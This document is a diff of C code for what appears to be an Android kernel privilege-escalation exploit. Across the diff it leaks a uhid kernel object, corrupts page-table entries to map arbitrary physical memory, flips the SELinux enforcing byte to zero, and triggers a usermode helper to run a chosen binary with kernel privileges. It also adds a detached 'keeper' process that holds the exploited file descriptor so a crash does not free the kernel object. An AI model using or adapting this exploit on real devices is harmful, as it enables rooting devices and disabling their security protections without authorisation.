@@ -12,6 +12,7 @@
 #include <errno.h>
 #include <fcntl.h>
 #include <sched.h>
+#include <signal.h>
 #include <stdarg.h>
 #include <stdint.h>
 #include <stdio.h>
@@ -19,6 +20,7 @@
 #include <string.h>
 #include <sys/mman.h>
 #include <sys/prctl.h>
+#include <sys/socket.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
 #include <unistd.h>
@@ -73,6 +75,7 @@ static void check(int cond, const char *name) {
     if (cond) logmsg("CHECK PASS %s", name);
     else { logmsg("CHECK FAIL %s", name); g_fail++; }
 }
+#include "ksu_umh.inc"
 #include "ksu_gate.inc"
 static int write_append(const char *path, const char *s) {
     int fd = open(path, O_WRONLY | O_APPEND);
@@ -408,6 +411,102 @@ static uint8_t *spray_pte_pages(int regions, const char *tag) {
 #define KB_PRE_HOOK() ccs_hist_remove()
 #include "kread_batch.inc"
 
+/* ---------- keeper / pause_retain ----------
+ * Detached keeper child holding duplicate references (SCM_RIGHTS) to
+ * hazardous fds (the uhid fd whose kernel object backs the OOB write source)
+ * so an unexpected death of the main process only drops its own reference and
+ * never destroys the kernel object.  Forked before any page-table corruption
+ * (never inherits corrupted PTEs); stdio redirected to /dev/null so it does
+ * not hold the caller's pipes open.  pause_retain parks forever instead of
+ * exiting when the PTE state is uncertain (exit_mmap would walk bad PTEs). */
+static int g_keeper_sock = -1;
+static pid_t g_keeper_pid = -1;
+static void keeper_child(int sock) {
+    int nf = open("/dev/null", O_RDWR);
+    if (nf >= 0) { dup2(nf, 0); dup2(nf, 1); dup2(nf, 2); if (nf > 2) close(nf); }
+    sigset_t set; sigfillset(&set); sigprocmask(SIG_BLOCK, &set, NULL);
+    prctl(PR_SET_NAME, "769c-keeper", 0, 0, 0);
+    for (;;) {
+        char cbuf[CMSG_SPACE(sizeof(int))];
+        char b[8];
+        struct iovec iov = { .iov_base = b, .iov_len = sizeof(b) };
+        struct msghdr msg;
+        memset(&msg, 0, sizeof(msg));
+        msg.msg_iov = &iov; msg.msg_iovlen = 1;
+        msg.msg_control = cbuf; msg.msg_controllen = sizeof(cbuf);
+        ssize_t n = recvmsg(sock, &msg, 0);
+        if (n <= 0) { pause(); continue; } /* parent gone: park holding fds */
+        if (b[0] == 'q') _exit(0);         /* normal cleanup: release fds */
+        /* received fd is intentionally never closed */
+    }
+}
+static void keeper_start(void) {
+    if (g_keeper_sock >= 0) return;
+    int sv[2];
+    if (socketpair(AF_UNIX, SOCK_DGRAM | SOCK_CLOEXEC, 0, sv) != 0) {
+        logmsg("keeper: socketpair failed errno=%d", errno);
+        return;
+    }
+    pid_t p = fork();
+    if (p < 0) { logmsg("keeper: fork failed errno=%d", errno); close(sv[0]); close(sv[1]); return; }
+    if (p == 0) { close(sv[0]); setsid(); keeper_child(sv[1]); _exit(0); }
+    close(sv[1]);
+    g_keeper_sock = sv[0];
+    g_keeper_pid = p;
+    logmsg("keeper: started pid=%d", (int)p);
+}
+static int keeper_hold_fd(int fd) {
+    if (g_keeper_sock < 0 || fd < 0) return -1;
+    char b = 'f';
+    struct iovec iov = { .iov_base = &b, .iov_len = 1 };
+    char cbuf[CMSG_SPACE(sizeof(int))];
+    memset(cbuf, 0, sizeof(cbuf));
+    struct msghdr msg;
+    memset(&msg, 0, sizeof(msg));
+    msg.msg_iov = &iov; msg.msg_iovlen = 1;
+    msg.msg_control = cbuf; msg.msg_controllen = sizeof(cbuf);
+    struct cmsghdr *cm = CMSG_FIRSTHDR(&msg);
+    cm->cmsg_level = SOL_SOCKET; cm->cmsg_type = SCM_RIGHTS; cm->cmsg_len = CMSG_LEN(sizeof(int));
+    memcpy(CMSG_DATA(cm), &fd, sizeof(int));
+    ssize_t n = sendmsg(g_keeper_sock, &msg, 0);
+    logmsg("keeper: hold fd=%d rc=%zd errno=%d", fd, n, n < 0 ? errno : 0);
+    return n == 1 ? 0 : -1;
+}
+static void keeper_release(void) {
+    int sr = -1, se = 0;
+    if (g_keeper_sock >= 0) {
+        /* normal cleanup: tell the keeper to exit and drop its held fds.
+         * (kill(SIGKILL) can fail with EPERM after the gate's setresuid(0),
+         * so a socket byte is the reliable release path; an abrupt death of
+         * the parent closes the socket and makes the keeper park instead.) */
+        char q = 'q';
+        sr = (int)send(g_keeper_sock, &q, 1, 0);
+        se = errno;
+        close(g_keeper_sock);
+        g_keeper_sock = -1;
+    }
+    if (g_keeper_pid > 0) { (void)kill(g_keeper_pid, SIGKILL); g_keeper_pid = -1; }
+    logmsg("keeper: released send_rc=%d errno=%d", sr, se);
+}
+static void pause_retain(const char *why) {
+    sigset_t set; sigfillset(&set); sigprocmask(SIG_BLOCK, &set, NULL);
+    logmsg("PAUSE_RETAIN %s (parking, ignoring catchable signals)", why);
+    for (;;) pause();
+}
+
+/* Map selinux_state via a fresh PTE slot and return the enforcing byte
+ * (used by the KSU_UMH_TEST hook; the gate path uses its own PA_S slot). */
+static volatile uint8_t *umh_enf_byte(volatile uint64_t *pte, uint8_t *region,
+                                      uint64_t pa_base, uint64_t pte_flags, int slot) {
+    pte[slot] = 0;
+    kg_dsb_ish(); kg_isb();
+    logmsg("UMH enforce map: PTE[%d]=PA_S(0x%llx)", slot, (unsigned long long)(pa_base + KG_OFF_PA_S));
+    pte[slot] = (pa_base + KG_OFF_PA_S) | pte_flags;
+    kg_dsb_ish(); kg_isb();
+    logmsg("UMH enforce pte readback=0x%llx", (unsigned long long)pte[slot]);
+    return (volatile uint8_t *)(region + (size_t)slot * 0x1000 + KG_OFF_ENFORCING);
+}
+
 /* ---------------- cleanup ---------------- */
 static void ccs_teardown(void) {
     ccs_hist_remove();
@@ -464,6 +563,7 @@ static void cleanup(void) {
     }
     reset_trace();
     if (g_uhid_fd >= 0) { close(g_uhid_fd); g_uhid_fd = -1; }
+    keeper_release();
     logmsg("cleanup: done");
 }
 
@@ -830,7 +930,8 @@ int main(int argc, char **argv) {
     logmsg("A5 start tid=%d uid=%d slide=0x%llx pa_base=0x%llx spray=%d spray_b=%d target_cpu=%d read_cpu=%d",
            g_pid, (int)getuid(), (unsigned long long)g_slide, (unsigned long long)g_pa_base,
            spray_n, spray_b, g_tcpu, g_rcpu);
-    if (precheck() != 0) { logmsg("ABORT precheck"); return 2; }
+    keeper_start();
+    if (precheck() != 0) { logmsg("ABORT precheck"); keeper_release(); return 2; }
     {
         long work_kb = g_orig_buf_kb >= 4000 ? g_orig_buf_kb : 16387;
         long orig_pages = work_kb * 1024 / 4080;
@@ -874,6 +975,7 @@ int main(int argc, char **argv) {
     fault_page();
     if (leak_uhid_addr(&input_buf, &obj) != 0) { logmsg("ABORT leak"); disable_kmalloc_event(); if (kmalloc_was_enabled) write_plain(TR "/events/kmem/kmalloc/enable", "1"); cleanup(); return 3; }
     logmsg("uhid obj=0x%llx input_buf=0x%llx", (unsigned long long)obj, (unsigned long long)input_buf);
+    keeper_hold_fd(g_uhid_fd);
     check((input_buf >> 48) == 0xffff, "uhid_input_buf_kernel_ptr");
     disable_kmalloc_event();
     if (kmalloc_was_enabled) {
@@ -1020,7 +1122,6 @@ int main(int argc, char **argv) {
         tmark("p3_pg");
         memset(good, 0, sizeof(good));
         {
-            uint32_t lo_exp = (uint32_t)(pte_zero & 0xffffffffULL);
             uint8_t hi_exp = (uint8_t)((pte_zero >> 56) & 0xff);
             /* 2 slots per page: 6 low bytes of PTE[0] (pte_zero) + top byte at +7 */
             uint32_t lo6 = (uint32_t)(pte_zero & 0xffffffffULL);
@@ -1141,7 +1242,7 @@ int main(int argc, char **argv) {
         }
         logmsg("neighbour corrupted without self-map -> halting without exit to avoid zap of bad PTEs");
         check(0, "selfmap_region_found_32_repair");
-        for (;;) sleep(3600);
+        pause_retain("selfmap_region_not_found_after_oob");
     }
 
     /* Phase 7: verify full-page PTE view via self-map */
@@ -1167,7 +1268,27 @@ int main(int argc, char **argv) {
                (unsigned long long)u0, (unsigned long long)u1, (unsigned long long)q[0]);
         check(u0 == q[0] && u1 == q[0], "selfmap_arbitrary_pa_mapping");
     }
+    if (getenv("KSU_UMH_TEST")) {
+        const char *uh = getenv("KSU_UMH_HELPER");
+        const char *um = getenv("KSU_UMH_MARKER");
+        volatile uint8_t *ef = umh_enf_byte(pte, region, g_pa_base, PTE_FLAGS_N, 200);
+        logmsg("UMH enforce before=%u", (unsigned)*ef);
+        *ef = 0; kg_dsb_ish();
+        { long ev = -1; kg_read_int_file("/sys/fs/selinux/enforce", &ev); logmsg("UMH enforce set 0 readback=%ld", ev); }
+        const char *ud = getenv("KSU_UMH_DONE");
+        int ur = ksu_umh_trigger(pte, region, obj, g_slide, PTE_FLAGS_N,
+                                 (uh && *uh) ? uh : "/data/local/tmp/umh_test_helper",
+                                 (um && *um) ? um : "/data/local/tmp/umh_test_marker.txt",
+                                 (ud && *ud) ? ud : "UMH_TEST_DONE",
+                                 30000, "TEST");
+        *ef = 1; kg_dsb_ish();
+        { long ev = -1; kg_read_int_file("/sys/fs/selinux/enforce", &ev); logmsg("UMH enforce restored 1 readback=%ld", ev); }
+        pte[200] = 0; kg_dsb_ish(); kg_isb();
+        logmsg("UMH test result=%d", ur);
+        check(ur == 0, "umh_trigger_test");
+    }
     if (getenv("KSU_GATE")) {
+        kg_umh_obj = obj;
         int kgf = ksu_gate_selfmap_run(pte, region, 100, 200, g_pa_base, g_slide, PTE_FLAGS_N, "L3");
         check(kgf == 0, "ksu_gate_all"); tmark("gate_done");
     }
